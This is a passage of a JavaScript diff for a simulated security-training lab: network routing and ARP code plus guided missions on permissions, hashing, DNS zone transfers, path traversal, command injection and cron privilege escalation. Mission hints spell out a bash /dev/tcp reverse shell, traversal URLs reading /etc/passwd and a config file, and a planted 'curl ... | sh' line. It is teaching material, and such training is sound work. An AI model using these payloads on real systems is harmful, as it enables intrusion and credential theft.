+        for (const n of h2.nics) if (n.up && n.seg === seg && n.addrs.some((a) => a.ip === ip)) return { h: h2, n };
+      }
+      return null;
+    }
+    byMac(mac, seg) {
+      for (const h2 of Object.values(this.hosts)) if (!h2.down) {
+        for (const n of h2.nics) if (n.up && n.seg === seg && n.mac === mac) return { h: h2, n };
+      }
+      return null;
+    }
+    /* which card answers for this next hop? ARP spoofing changes the answer. */
+    neighbour(h2, ip, seg) {
+      const e = h2.arp[ip];
+      if (e?.perm) return this.byMac(e.mac, seg);
+      const real = this.nicOn(ip, seg), s2 = this.spoof;
+      if (s2 && s2.seg === seg && s2.ips.includes(ip) && this.hosts[s2.by] && !this.hosts[s2.by].down && !this.hosts[s2.by].isolated && h2.name !== s2.by) return { h: this.hosts[s2.by], n: this.hosts[s2.by].nics.find((n) => n.seg === seg) };
+      return real;
+    }
+    walk(from, dst, port, reply) {
+      const hops = [];
+      let cur = from, src = null;
+      if (from.ips.includes(dst)) return { ok: true, hops, src: dst, host: from };
+      for (let i = 0; i < 30; i++) {
+        const r = this.route(cur, dst);
+        if (!r) return { ok: false, why: "noroute", at: cur, hops, src };
+        src ??= r.src;
+        const nh = r.via || dst, m2 = this.neighbour(cur, nh, r.seg);
+        if (!cur.arp[nh]?.perm) cur.arp[nh] = { mac: m2?.n.mac || null, dev: r.dev };
+        if (!m2) return { ok: false, why: "hostdown", at: cur, hops, src };
+        const n = m2.h;
+        hops.push({ host: n, ip: n.ips.includes(nh) ? nh : m2.n.addrs[0]?.ip });
+        if (n.ips.includes(dst)) return { ok: true, hops, src, host: n };
+        if (!n.forward || n.isolated) return { ok: false, why: "noforward", at: n, hops, src };
+        if (!reply && port != null && !n.forwards(src, dst, port)) return { ok: false, why: "filtered", at: n, hops, src };
+        cur = n;
+      }
+      return { ok: false, why: "loop", at: cur, hops, src };
+    }
+    /* there and back again: an answer needs a route home too */
+    trip(from, dst, port) {
+      const p = this.walk(from, dst, port);
+      if (!p.ok || p.host === from) return p;
+      if (p.host.isolated || from.isolated) return { ...p, ok: false, why: "isolated" };
+      const b = this.walk(p.host, p.src, port, true);
+      return b.ok ? p : { ...p, ok: false, why: "noreturn", at: b.at, back: b };
+    }
+    learn(h2, ip) {
+      if (this.routed) {
+        this.walk(h2, ip, null);
+        return;
+      }
+      const near = h2.ips.some((i) => net24(i) === net24(ip));
+      const o = near && this.byIp(ip);
+      if (o) h2.arp[ip] ??= { mac: o.nics.find((n) => n.addrs.some((a) => a.ip === ip))?.mac, dev: "eth0" };
+    }
+    /* reach(), with the packets it would put on the wire */
+    knock(from, dst, port) {
+      const r = this.reach(from, dst, port);
+      if (r.src === "127.0.0.1" || !r.src || r.state === "unreachable") return r;
+      const sport2 = rand(4e4, 6e4), seq = rand(1e5, 9e8), C = { src: r.src, dst, sport: sport2, dport: port, proto: "TCP" }, S = { src: dst, dst: r.src, sport: port, dport: sport2, proto: "TCP" };
+      this.pkt({ ...C, flags: "S", seq });
+      if (r.state === "open") {
+        this.pkt({ ...S, flags: "S.", seq: seq + 5077, ack: seq + 1 });
+        this.pkt({ ...C, flags: ".", ack: 1 });
+      } else if (r.state === "closed") this.pkt({ ...S, flags: "R.", ack: seq + 1 });
+      else {
+        this.pkt({ ...C, flags: "S", seq });
+        this.pkt({ ...C, flags: "S", seq });
+      }
+      return { ...r, sport: sport2 };
     }
     /* from: Host or raw IP string */
     reach(from, dst, port) {
@@ -4783,6 +5731,17 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         return { state: s3 ? "open" : "closed", host: from, svc: s3, src: "127.0.0.1" };
       }
       const h2 = this.byIp(dst);
+      if (this.routed && typeof from !== "string") {
+        if (h2 === from) {
+          const s4 = h2.svcOn(port);
+          return { state: s4 ? "open" : "closed", host: h2, svc: s4, src: dst };
+        }
+        const t = this.trip(from, dst, port);
+        if (!t.ok) return { state: t.why === "filtered" ? "filtered" : "unreachable", host: t.why === "filtered" ? h2 : null, src: t.src };
+        if (!h2.fwAllows(t.src, port)) return { state: "filtered", host: h2, src: t.src };
+        const s3 = h2.svcOn(port);
+        return { state: s3 && s3.bind !== "127.0.0.1" ? "open" : "closed", host: h2, svc: s3, src: t.src };
+      }
       if (!src) src = from.ips.find((i) => this.routable(i, dst));
       if (!h2 || h2.down || !src || !this.routable(src, dst) || from.isolated) return { state: "unreachable", host: null, src };
       if (h2 === from) {
@@ -4806,7 +5765,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       return ev;
     }
     pkt(p) {
-      this.packets.push({ no: this.packets.length + 1, t: Date.now(), ...p });
+      this.packets.push({ no: ++this.seq, t: Date.now(), ...p });
       if (this.packets.length > 3e3) this.packets.shift();
       this.emit("pkt");
     }
@@ -4833,6 +5792,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       if (r.state === "unreachable") return { status: 0, err: `Failed to connect to ${u.hostname} port ${port}: No route to host` };
       if (r.state === "filtered") return { status: 0, err: `Failed to connect to ${u.hostname} port ${port}: Connection timed out` };
       if (r.state === "closed") return { status: 0, err: `Failed to connect to ${u.hostname} port ${port}: Connection refused` };
+      const sport2 = this.knock(from, ip, port).sport || rand(4e4, 6e4);
       if (!r.svc.site) return { status: 0, err: `Received non-HTTP response from ${u.hostname}:${port}` };
       const form = Object.fromEntries(new URLSearchParams(body));
       const req = { method, url: u, path: decodeURIComponent(u.pathname), q: Object.fromEntries(u.searchParams), form, headers, cookies, ip: r.src, tls: u.protocol === "https:" };
@@ -4842,8 +5802,8 @@ Host: ${u.host}\r
 ` + Object.entries(headers).map(([k, v]) => `${k}: ${v}\r
 `).join("") + (Object.keys(cookies).length ? `Cookie: ${Object.entries(cookies).map((x) => x.join("=")).join("; ")}\r
 ` : "") + "\r\n" + body;
-        this.pkt({ src: r.src, dst: ip, proto: "HTTP", sport: rand(4e4, 6e4), dport: port, info: `${method} ${u.pathname + u.search} HTTP/1.1`, data: head });
-      } else this.pkt({ src: r.src, dst: ip, proto: "TLSv1.3", sport: rand(4e4, 6e4), dport: port, info: "Application Data", data: Array.from({ length: 90 }, () => String.fromCharCode(rand(33, 250))).join("") });
+        this.pkt({ src: r.src, dst: ip, proto: "HTTP", flags: "P.", sport: sport2, dport: port, info: `${method} ${u.pathname + u.search} HTTP/1.1`, data: head });
+      } else this.pkt({ src: r.src, dst: ip, proto: "TLSv1.3", flags: "P.", sport: sport2, dport: port, info: "Application Data", data: Array.from({ length: 90 }, () => String.fromCharCode(rand(33, 250))).join("") });
       let res;
       try {
         res = await r.svc.site.handle(req, r.host);
@@ -4854,7 +5814,7 @@ Host: ${u.host}\r
       res.headers = { Server: `${r.svc.product.toLowerCase()}/${r.svc.version}`, "Content-Type": "text/html", ...res.headers };
       const ua = headers["User-Agent"] || "Mozilla/5.0 (X11; Linux x86_64) Firefox/140.0";
       this.log(r.host, "web", `${r.src} - - [${clfDate(Date.now())}] "${method} ${u.pathname + u.search} HTTP/1.1" ${res.status} ${String(res.body || "").length} "-" "${ua}"`, { ip: r.src, path: u.pathname + u.search, status: res.status, ua, method, body, type: "http" });
-      if (!req.tls) this.pkt({ src: ip, dst: r.src, proto: "HTTP", sport: port, dport: rand(4e4, 6e4), info: `HTTP/1.1 ${res.status}`, data: `HTTP/1.1 ${res.status}\r
+      if (!req.tls) this.pkt({ src: ip, dst: r.src, proto: "HTTP", flags: "P.", sport: port, dport: sport2, info: `HTTP/1.1 ${res.status}`, data: `HTTP/1.1 ${res.status}\r
 ` + Object.entries(res.headers).map(([k, v]) => `${k}: ${v}\r
 `).join("") + "\r\n" + String(res.body || "").slice(0, 1500) });
       this.emit("http", { req, res, from: srcH?.name || from, host: r.host.name });
@@ -4871,7 +5831,13 @@ Host: ${u.host}\r
   var SHELLS = "/bin/bash";
   var Host = class {
     constructor(w, d) {
-      Object.assign(this, { w, name: d.name, ips: d.ips || [d.ip], os: d.os || "Debian GNU/Linux 12", role: d.role || "", kind: d.kind || "server", fw: { on: false, def: "allow", rules: [], bans: /* @__PURE__ */ new Set() }, procs: [], svc: {}, fails: {}, sessions: [], pid: 1200, conns: [] });
+      Object.assign(this, { w, name: d.name, ips: d.ips || [d.ip], os: d.os || "Debian GNU/Linux 12", role: d.role || "", kind: d.kind || "server", fw: { on: false, def: "allow", rules: [], bans: /* @__PURE__ */ new Set(), froutes: [], rdef: "deny" }, procs: [], svc: {}, fails: {}, sessions: [], pid: 1200, conns: [], arp: {}, rt: [], forward: !!d.forward });
+      const each = (v, k) => Array.isArray(v) ? v[k] : v;
+      this.nics = this.ips.map((ip, k) => ({ dev: "eth" + k, mac: macOf(`${d.name}-${k}`), up: !(d.nicDown || []).includes(k), seg: each(d.seg, k) || net24(ip), addrs: [{ ip, plen: each(d.plen, k) || 24 }] }));
+      this.syncNics();
+      if (d.gw) this.rt.push({ dst: "0.0.0.0/0", via: d.gw, dev: "eth0" });
+      for (const [dst, via] of Object.entries(d.rt || {})) this.rt.push({ dst, via, dev: "eth0" });
+      if (this.nics.length > 1) for (const r of this.rt) r.dev = this.nics.find((n) => n.addrs.some((a) => inCidr(r.via, `${a.ip}/${a.plen}`)))?.dev || r.dev;
       this.fs = new FS(Date.now() - 864e5 * 9);
       const fs = this.fs;
       for (const x of ["/bin", "/sbin", "/etc", "/home", "/opt", "/srv", "/usr/bin", "/usr/share", "/var/log/nginx", "/var/www", "/var/spool/cron", "/proc"]) fs.mkdirp(x);
@@ -4887,7 +5853,10 @@ Host: ${u.host}\r
       for (const b of ["sudo", "passwd", "su"]) fs.get("/usr/bin/" + b).mode = 2541;
       fs.put("/etc/hostname", this.name + "\n");
       fs.put("/etc/hosts", `127.0.0.1 localhost
-${this.ips[0]} ${this.name}
+${d.ips?.[0] || d.ip} ${this.name}
+`);
+      fs.put("/etc/resolv.conf", `# DNS servers this machine asks
+nameserver ${d.ns || "10.10.10.2"}
 `);
       fs.put("/etc/os-release", `PRETTY_NAME="${this.os}"
 ID=${/Arch/.test(this.os) ? "arch" : "debian"}
@@ -5001,6 +5970,15 @@ MaxAuthTries 6
         if (m2 && !l.trim().startsWith("#")) o[m2[1].toLowerCase()] ??= m2[2].trim().toLowerCase();
       }
       return o;
+    }
+    syncNics() {
+      this.ips = this.nics.filter((n) => n.up).flatMap((n) => n.addrs.map((a) => a.ip));
+    }
+    /* a router's forwarding rules (ufw route ...). Like ufw, ping is let through. */
+    forwards(src, dst, port) {
+      if (!this.fw.on || port === "icmp") return true;
+      for (const r of this.fw.froutes) if (inCidr(src, r.from) && inCidr(dst, r.to) && (r.port === "any" || +r.port === +port)) return r.act === "allow";
+      return this.fw.rdef === "allow";
     }
     svcOn(port) {
       return Object.values(this.svc).find((s2) => s2.active && s2.port === +port);
@@ -5119,6 +6097,21 @@ ${SOC_KEY}
       w.emit("uptime");
     });
   }
+  function cron(w, h2, ms = 12e3) {
+    return w.every(ms, async () => {
+      for (const f2 of [...h2.fs.list("/etc/cron.d").map((n) => "/etc/cron.d/" + n), ...h2.fs.list("/var/spool/cron").map((n) => "/var/spool/cron/" + n)]) for (const l of h2.fs.read(f2).split("\n")) {
+        const sys = f2.startsWith("/etc");
+        const m2 = l.match(sys ? /^\S+ \S+ \S+ \S+ \S+ (\S+) (.+)$/ : /^\S+ \S+ \S+ \S+ \S+ (.+)$/);
+        if (!m2 || l[0] === "#") continue;
+        const u = sys ? m2[1] : f2.split("/").pop(), cmd = sys ? m2[2] : m2[1];
+        if (h2.users[u]) {
+          await w.run(h2, u, cmd);
+          w.log(h2, "sys", `CRON[${rand(3e3, 9e3)}]: (${u}) CMD (${cmd})`, { user: u, type: "cron" });
+          w.emit("cron", { host: h2.name, user: u, cmd });
+        }
+      }
+    });
+  }
 
   // src/ui/session.js
   var Session = class {
@@ -5150,13 +6143,13 @@ ${SOC_KEY}
           x.err("usage: submit FLAG{...}\n");
           return 1;
         }
-        const ok = self.validFlags.has(v);
+        const ok2 = self.validFlags.has(v);
         const dup = self.flagsFound.has(v);
-        if (ok) self.flagsFound.add(v);
-        x.w.emit("flag", { v, ok, dup });
-        x.out((ok ? "\x1B[32m" : "\x1B[31m") + (ok ? dup ? "Already captured \u2014 nice." : "Correct! Flag accepted." : "That is not a valid flag for this lab.") + "\x1B[0m\n");
-        self.onFlag?.(v, ok);
-        return ok ? 0 : 1;
+        if (ok2) self.flagsFound.add(v);
+        x.w.emit("flag", { v, ok: ok2, dup });
+        x.out((ok2 ? "\x1B[32m" : "\x1B[31m") + (ok2 ? dup ? "Already captured \u2014 nice." : "Correct! Flag accepted." : "That is not a valid flag for this lab.") + "\x1B[0m\n");
+        self.onFlag?.(v, ok2);
+        return ok2 ? 0 : 1;
       };
     }
     stepDone(i) {
@@ -5184,8 +6177,1108 @@ ${SOC_KEY}
     }
   };
 
-  // src/missions/missions.js
+  // src/missions/helpers.js
   var flagFor = (slug) => `FLAG{${slug}-${Array.from({ length: 6 }, () => "0123456789abcdef"[rand(0, 15)]).join("")}}`;
+  var mine = (c2, o = {}) => ({ c: c2, owner: "learner", ...o });
+  var rootOnly = (c2) => ({ c: c2, owner: "root", mode: 384 });
+  var START = { entry: { host: "tayri", user: "learner" } };
+  var submitStep = (text, hint) => ({ do: text, hint, check: (p) => p.flags.size > 0 });
+
+  // src/missions/packs/foundations.js
+  var FOUNDATIONS = [{
+    id: "term-perms",
+    track: "Foundations",
+    level: 1,
+    time: 12,
+    title: "Decide who can read a file",
+    brief: `Every file on Linux has an **owner** and a set of **permissions**. \`ls -l\` shows them as letters:
+
+\`-rw-r-----\` reads in groups of three: the owner may read and write (\`rw-\`), the group may read (\`r--\`), and everybody else gets nothing (\`---\`).
+
+**chmod** changes them. Each group is a number: read is 4, write is 2, run is 1, and you add them up. So \`600\` means the owner can read and write and nobody else can do anything.
+
+A colleague copied a login key onto your machine and got the permissions wrong. Put that right, then use the key to log in to **files01** as the user **backup**.`,
+    build(w) {
+      const flag = this._flag = flagFor("permissions");
+      this._open = pick(["payroll.csv", "rota.txt", "suppliers.txt"]);
+      const doc = (n) => ({ [`/home/learner/shared/${n}`]: mine("Example data for this lesson.\n", { mode: n === this._open ? 438 : 416 }) });
+      attacker(w, { files: { ...doc("payroll.csv"), ...doc("rota.txt"), ...doc("suppliers.txt"), "/home/learner/backup_key": mine("-----BEGIN OPENSSH PRIVATE KEY-----\nKEY-backup\n-----END OPENSSH PRIVATE KEY-----\n", { mode: 420 }) } });
+      w.addHost({ name: "files01", ip: "10.10.10.30", dns: ["files.tayri.lab"], role: "File server", services: [{ name: "ssh" }], users: { backup: { keys: ["KEY-backup"] } }, files: { "/home/backup/vault.txt": { c: `${flag}
+`, owner: "backup", mode: 0 } } });
+      return START;
+    },
+    steps: [
+      { do: "List the files in the `shared` folder with their permissions. Exactly one of them can be **changed by everybody** on this machine. Which one?", hint: "ls -l shared   Look for a w in the last group of three letters, as in -rw-rw-rw-.", ask: { accept() {
+        return this._open;
+      }, why: "The last three letters are for everybody else, and a w there means anyone can change the file.", nope: "Look at the last three letters of each line and find the one with a w." } },
+      { do: "Close that file: the owner may read and write, the group may read, everybody else gets nothing.", hint: "Owner 4+2, group 4, others 0. So: chmod 640 shared/FILENAME", check: (p) => (p.host("tayri").fs.get(`/home/learner/shared/${p._mission._open}`)?.mode & 511) === 416 },
+      { do: "Try to log in with the key you were given. SSH refuses to use it. Read the warning to see why.", hint: "ssh -i backup_key backup@files01   When it asks for a password instead, press Ctrl+C.", check: (p) => p.out(/UNPROTECTED PRIVATE KEY/, /ssh/) },
+      { do: "A private key must be readable by its owner only. Fix the permissions of `backup_key`.", hint: "chmod 600 backup_key", check: (p) => (p.host("tayri").fs.get("/home/learner/backup_key")?.mode & 63) === 0 },
+      { do: "Log in with the key.", hint: "ssh -i backup_key backup@files01", check: (p) => p.cmds.some((c2) => c2.now?.host === "files01" && c2.now?.user === "backup") },
+      submitStep("There is a `vault.txt` in your new home folder, but even you cannot read it. You are its owner, so give yourself permission, read it, and submit the flag.", "chmod 600 vault.txt   then   cat vault.txt   then   submit FLAG{...}")
+    ]
+  }, {
+    id: "term-services",
+    track: "Foundations",
+    level: 2,
+    time: 12,
+    title: "See what a machine is running",
+    brief: `A running program is a **process**, and it has a number called a **PID**. A process that starts by itself and waits in the background to do a job, like a web server, is a **service**.
+
+Knowing what normal looks like is how you notice what is not. Three commands cover most of it:
+
+- \`ps aux\` and \`top\` list processes
+- \`systemctl\` lists and controls services
+- \`ss -tulpn\` lists the network ports that services listen on
+
+Your machine is slow, and its status page stopped working. Find out why.`,
+    build(w) {
+      const flag = this._flag = flagFor("services");
+      const port = this._port = String(rand(8100, 8900));
+      const h2 = attacker(w, { services: [{ name: "status-page", product: "statuspage", version: "2.4", user: "www-data", port: +port, bind: "127.0.0.1", active: false, site: new PageSite({ "/": `<h1>All systems normal</h1>
+<p>${flag}</p>
+` }) }, { name: "print", product: "cupsd", version: "2.4.2", port: 631, bind: "127.0.0.1" }] });
+      h2.proc("root", "/usr/sbin/rsyslogd -n", { cpu: 0.2 });
+      h2.proc("learner", "/usr/bin/pipewire", { cpu: 0.4 });
+      this._pid = String(h2.proc("www-data", "/var/tmp/.cache/mathd --threads 8 --quiet", { cpu: 97.4, mem: 31.2 }).pid);
+      return START;
+    },
+    steps: [
+      { do: "Something is eating the processor. Find the process that uses the most CPU. What is its **PID**?", hint: "top puts the busiest process first. The PID is the number in the first column.", ask: { accept() {
+        return this._pid;
+      }, why: "It also runs from a hidden folder in /var/tmp, which is a bad sign: real services live in /usr.", nope: "Run top and take the number in the first column of the first line." } },
+      { do: "Stop it. It belongs to another user, so you need `sudo`.", hint: "sudo kill PID   with the number you just found", check: (p) => !p.host("tayri").procs.some((q) => /mathd/.test(q.cmd)) },
+      { do: "Now the status page. List the services on this machine and find the one that is **inactive**.", hint: "systemctl   (without anything after it)", check: (p) => p.cmds.some((c2) => /^(sudo\s+)?systemctl( list-units)?$/.test(c2.line)) || p.ran(/systemctl status status-page/) },
+      { do: "Start that service.", hint: "sudo systemctl start status-page", check: (p) => !!p.host("tayri").svc["status-page"].active },
+      { do: "A service that talks over the network listens on a **port**. Which port does the status page listen on?", hint: 'ss -tulpn   Find the line with "statuspage". The port is the number after 127.0.0.1:', ask: { accept() {
+        return this._port;
+      }, why: "The address 127.0.0.1 in front of it means only this machine itself can connect.", nope: "Run ss -tulpn and read the number after the colon on the statuspage line." } },
+      submitStep("Open the status page from the terminal and submit the flag it shows.", "curl http://localhost:PORT/   with the port you found")
+    ]
+  }, {
+    id: "term-crypto",
+    track: "Foundations",
+    level: 2,
+    time: 15,
+    title: "Tell encoding, hashing and encryption apart",
+    brief: `Three things turn readable data into gibberish, and mixing them up causes real breaches:
+
+- **Encoding** (base64) only changes the format. Anyone can turn it back. It protects nothing.
+- **Hashing** (SHA-256) makes a short fingerprint. You cannot turn it back, but the same input always gives the same fingerprint, so it shows whether a file was changed.
+- **Encryption** (AES) locks data with a key. With the key you get everything back. Without it you get nothing.
+
+Your home folder has one job for each of them.`,
+    build(w) {
+      const flag = this._flag = flagFor("crypto");
+      const pass = this._pass = strong();
+      const names = ["installer.sh", "library.bin", "readme.txt"];
+      this._bad = pick(names);
+      const good = Object.fromEntries(names.map((n) => [n, `${n} version 3.1
+build ${rand(1e3, 9999)}
+`]));
+      const h2 = attacker(w, { files: {
+        "/home/learner/note.b64": mine(b64e(`Hi! The passphrase for vault.enc is ${pass}
+Nobody can read this because it looks scrambled, right?
+`) + "\n"),
+        "/home/learner/download/SHA256SUMS": mine(names.map((n) => `${sha2562(good[n])}  ${n}`).join("\n") + "\n"),
+        ...Object.fromEntries(names.map((n) => [`/home/learner/download/${n}`, mine(good[n] + (n === this._bad ? "curl http://203.0.113.66/x | sh\n" : ""))])),
+        "/home/learner/report.txt": mine("Customer report. Do not send this unencrypted.\n")
+      } });
+      h2.fs.put("/tmp/.v", `${flag}
+`, { owner: "learner" });
+      w.ready = w.run(h2, "learner", `openssl enc -aes-256-cbc -pbkdf2 -a -in /tmp/.v -out /home/learner/vault.enc -pass pass:${pass}`).then(() => h2.fs.rm("/tmp/.v"));
+      return START;
+    },
+    steps: [
+      { do: "**Encoding.** `note.b64` looks scrambled. Decode it and see how little that protected.", hint: "base64 -d note.b64", check: (p) => p.out(/The passphrase for vault/, /base64/) },
+      { do: "**Hashing.** The `download` folder has three files and a list of the fingerprints they should have. One file was changed on the way to you. Which one?", hint: "cd download   then   sha256sum -c SHA256SUMS   The changed file shows FAILED. Go back with cd ..", ask: { accept() {
+        return this._bad;
+      }, why: "Its fingerprint no longer matches. Someone added a line to that file, and even one changed letter gives a completely different hash.", nope: "Run sha256sum -c SHA256SUMS inside the download folder and look for FAILED." } },
+      { do: "**Encryption.** Lock `report.txt` with a passphrase of your own and save the result as `report.enc`.", hint: "cd ~   then   openssl enc -aes-256-cbc -pbkdf2 -a -in report.txt -out report.enc   It asks you for a passphrase.", check: (p) => p.file("tayri", "/home/learner/report.enc", /^U2FsdGVkX1/) },
+      submitStep("Now unlock `vault.enc` with the passphrase from step 1, and submit the flag inside.", "openssl enc -d -aes-256-cbc -pbkdf2 -a -in vault.enc   The -d means decrypt. Type the passphrase when it asks.")
+    ]
+  }];
+
+  // src/missions/packs/attack.js
+  var ATTACK = [{
+    id: "recon-dns",
+    track: "Attack",
+    level: 2,
+    time: 14,
+    title: "Let DNS give the network away",
+    brief: `DNS is the phone book that turns names into addresses. A company usually has a second DNS server, and the two keep in step with a **zone transfer**: "send me the whole book."
+
+A careful administrator lets only the second server ask for that. A careless one lets anybody, and then a single question reveals every machine, including the ones nobody was supposed to know about.
+
+Your target is the domain \`tayri.lab\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("zone-transfer");
+      attacker(w);
+      const ip = this._ip = `10.10.10.${rand(60, 99)}`;
+      w.addHost({ name: "ns1", ip: "10.10.10.2", dns: ["ns1.tayri.lab"], role: "DNS server", services: [{ name: "dns", product: "BIND", version: "9.18", port: 53 }] });
+      shopHost(w, { site: { secret: "nothing here" } });
+      w.addHost({ name: "staging", ip, dns: ["staging-old.tayri.lab"], role: "Forgotten server", services: [{ name: "nginx", version: "1.14.0", site: new PageSite({ "/": "<h1>Staging</h1><p>Internal test copy. Do not link to this server.</p>", "/backup": '<h1>Index of /backup</h1><a href="/backup/deploy-notes.txt">deploy-notes.txt</a>', "/backup/deploy-notes.txt": { body: `Moved the shop to the new server. TODO: switch this one off.
+${flag}
+`, headers: { "Content-Type": "text/plain" } } }) }] });
+      w.zone = { "tayri.lab": [["NS", "ns1.tayri.lab"], ["MX", "10 mail.tayri.lab"], ["TXT", "v=spf1 mx -all"]], "ns1.tayri.lab": [["A", "10.10.10.2"]], "shop.tayri.lab": [["A", "10.10.10.20"]], "www.tayri.lab": [["CNAME", "shop.tayri.lab"]], "mail.tayri.lab": [["A", "10.10.10.25"]], "staging-old.tayri.lab": [["A", ip]] };
+      w.axfr = true;
+      return START;
+    },
+    steps: [
+      { do: "Find out which server is in charge of names for `tayri.lab`. Those are the **NS** records.", hint: "dig tayri.lab NS", check: (p) => p.out(/NS\s+ns1\.tayri\.lab/, /dig .*NS/i) },
+      { do: "Ask that server for the entire zone. The request type is called **AXFR**.", hint: "dig @ns1.tayri.lab tayri.lab AXFR", check: (p) => p.out(/staging-old/, /axfr/i) },
+      { do: "One of the names clearly was not meant for visitors. What is its **IP address**?", hint: "Look for a name that sounds like an old test machine.", ask: { accept() {
+        return this._ip;
+      }, why: "Old test copies are favourite targets: nobody updates them and nobody watches them.", nope: 'It is the address next to the name that contains "staging".' } },
+      { do: "That machine runs a web server. Guess its hidden folders with **gobuster**.", hint: "gobuster dir -u http://staging-old.tayri.lab -w /usr/share/wordlists/dirs.txt", check: (p) => p.out(/\/backup\s+\(Status: 200/, /gobuster/) },
+      submitStep("Look inside the folder you found, read the file in it, and submit the flag.", "curl http://staging-old.tayri.lab/backup   shows the file name. Then curl http://staging-old.tayri.lab/backup/deploy-notes.txt")
+    ]
+  }, {
+    id: "web-lfi",
+    track: "Attack",
+    level: 3,
+    time: 16,
+    title: "Read files the website never offered",
+    brief: `The shop lets visitors download product manuals with a link like \`/download?file=stove.txt\`. The server takes that name and glues it to the end of a folder path.
+
+But \`..\` means "one folder up". If the server does not check for it, you can walk out of the manuals folder and into the rest of the machine. This is called **path traversal**.
+
+Reading files sounds harmless. Follow it to the end and see where it leads. The target is \`shop.tayri.lab\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("traversal");
+      const pass = this._pass = strong(), user = this._user = pick(["martin", "elena", "yusuf", "ingrid"]);
+      attacker(w);
+      shopHost(w, { site: { secret: "nothing here" }, users: { [user]: { pass, gecos: "Web developer" } }, files: { "/var/www/shop/config.php": { c: `<?php
+// ${user}: same password as my login, will change it later
+$db_host = "10.10.20.30";
+$db_user = "shop";
+$db_pass = "${pass}";
+`, owner: "www-data", mode: 416 }, [`/home/${user}/flag.txt`]: { c: `${flag}
+`, owner: user, mode: 384 } } });
+      detectors(w);
+      customers(w);
+      return START;
+    },
+    steps: [
+      { do: "Use the download link the normal way first, to see what it does.", hint: 'curl "http://shop.tayri.lab/download?file=stove.txt"', check: (p) => p.out(/Gas stove manual/, /download/) },
+      { do: "Now climb out of the manuals folder and read `/etc/passwd`, the list of users on the machine. The manuals are four folders deep.", hint: 'curl "http://shop.tayri.lab/download?file=../../../../etc/passwd"', check: (p) => p.out(/root:x:0:0/, /download.*\.\.\//) },
+      { do: "Most lines in that file are system accounts. Which **user name** belongs to a real person?", hint: "People have a home folder under /home and a real shell, /bin/bash, at the end of the line.", ask: { accept() {
+        return this._user;
+      }, why: "Now you know a login name.", nope: "Look for the line with /home/ in it." } },
+      { do: "Web apps keep their database password in a settings file. This one is `config.php`, one folder above the manuals. Read it.", hint: 'curl "http://shop.tayri.lab/download?file=../config.php"', check: (p) => p.out(/db_pass/, /download.*config\.php/) },
+      { do: "People reuse passwords. Try the one you found with the user name you found, over SSH.", hint: "ssh USER@shop.tayri.lab   with the password from $db_pass", check: (p) => p.cmds.some((c2) => c2.now?.host === "web01" && c2.now?.user === p._mission._user) },
+      submitStep("A download link just gave you a login. Read `flag.txt` and submit the flag.", "cat flag.txt")
+    ]
+  }, {
+    id: "web-cmdi",
+    track: "Attack",
+    level: 4,
+    time: 18,
+    title: "Turn a ping page into a shell",
+    brief: `The shop has a forgotten admin tool at \`/admin/ping\`. You give it a host name, and the server runs the \`ping\` program with whatever you typed.
+
+On a command line, \`;\` ends one command and starts the next. If the page passes your text straight on, you can add a command of your own. That is **command injection**.
+
+The usual next move is a **reverse shell**: you wait on your machine with \`nc\`, and make the server connect back to you. Firewalls often block connections coming in, but allow connections going out.
+
+You need **two terminals** for this one. Open the second with **Super+Enter**.`,
+    build(w) {
+      const flag = this._flag = flagFor("injection");
+      attacker(w);
+      shopHost(w, { site: { openPing: true, secret: "nothing here" }, files: { "/var/www/flag.txt": { c: `${flag}
+`, owner: "www-data", mode: 384 } } });
+      detectors(w);
+      customers(w);
+      return START;
+    },
+    steps: [
+      { do: "Use the tool the way it was meant to be used: ping `127.0.0.1`. The page shows the exact command it ran.", hint: 'curl -d "host=127.0.0.1" http://shop.tayri.lab/admin/ping', check: (p) => p.out(/ping -c 1 127\.0\.0\.1/, /admin\/ping/) },
+      { do: "Add a second command after the address: `id`, which prints the user you are running as.", hint: 'curl -d "host=127.0.0.1; id" http://shop.tayri.lab/admin/ping', check: (p) => p.out(/uid=33\(www-data\)/, /admin\/ping/) },
+      { do: "Now get ready to catch a connection. In a second terminal (**Super+Enter**), listen on port 4444 and leave it running.", hint: "nc -lvnp 4444", check: (p) => p.w.listeners.has("10.10.14.5:4444") || p.w.data.revshell },
+      { do: "Back in the first terminal, inject a command that connects a shell to your machine, `10.10.14.5`, port 4444.", hint: `curl --data-urlencode "host=127.0.0.1; bash -c 'bash -i >& /dev/tcp/10.10.14.5/4444 0>&1'" http://shop.tayri.lab/admin/ping`, check: (p) => p.w.data.revshell },
+      submitStep("Look at the terminal with nc: its prompt changed, and you are now on the web server. Read `/var/www/flag.txt` there and submit the flag.", "cat /var/www/flag.txt")
+    ]
+  }, {
+    id: "privesc-cron",
+    track: "Attack",
+    level: 4,
+    time: 18,
+    title: "Get root to run your script",
+    brief: `**cron** runs jobs on a schedule. Many of those jobs run as **root**, the all-powerful user.
+
+That is safe as long as only root can change what they run. If an ordinary user can edit the script, that user decides what root does next.
+
+You are logged in as **deploy** on the web server (password \`dragon2025\`). No sudo this time. In this lab the job runs every few seconds, so you do not have to wait long.`,
+    build(w) {
+      const flag = this._flag = flagFor("cron-root");
+      attacker(w);
+      const h2 = shopHost(w, { users: { deploy: { pass: "dragon2025" } }, site: { secret: "nothing here" }, files: { "/etc/cron.d/backup": { c: "# nightly copy of the shop (every minute while we test it)\n* * * * * root /opt/backup/backup.sh\n" }, "/etc/cron.d/cleanup": { c: "30 3 * * 0 root /opt/backup/rotate.sh\n" }, "/opt/backup/backup.sh": { c: "#!/bin/bash\ncp /etc/shop/shop.conf /opt/backup/shop.conf.bak\n", mode: 511 }, "/opt/backup/rotate.sh": { c: "#!/bin/bash\nrm -f /opt/backup/old.bak\n", mode: 493 }, "/root/root.txt": rootOnly(`${flag}
+`) } });
+      cron(w, h2, 9e3);
+      return { ...START, autorun: "ssh deploy@shop.tayri.lab", autoAnswers: ["dragon2025"] };
+    },
+    steps: [
+      { do: "Read the scheduled jobs in `/etc/cron.d`. The word before the command is the user that runs it.", hint: "cat /etc/cron.d/*", check: (p) => p.out(/root \/opt\/backup\/backup\.sh/, /cron/) },
